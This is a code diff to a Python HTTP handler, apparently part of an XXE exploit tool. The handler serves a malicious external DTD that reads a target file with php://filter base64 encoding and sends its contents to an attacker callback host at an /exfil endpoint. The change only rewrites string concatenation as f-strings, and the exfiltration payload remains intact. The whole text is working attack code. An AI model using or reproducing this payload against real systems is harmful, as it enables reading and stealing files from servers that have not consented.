@@ -61,15 +61,8 @@ class CallbackHandler(BaseHTTPRequestHandler):
     def do_GET(self):
         if self.path == "/xxe.dtd":
             dtd = (
-                '<!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource='
-                + CallbackState.file_path
-                + '">\n'
-                '<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM '
-                "'http://"
-                + CALLBACK_HOST
-                + ':'
-                + str(CALLBACK_PORT)
-                + '/exfil?%file;'>">\n'
+                f'<!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource={CallbackState.file_path}">\n'
+                f'<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM \'http://{CALLBACK_HOST}:{CALLBACK_PORT}/exfil?%file;\'>">\n'
                 '%eval;\n%exfil;\n'
             )
             body = dtd.encode()
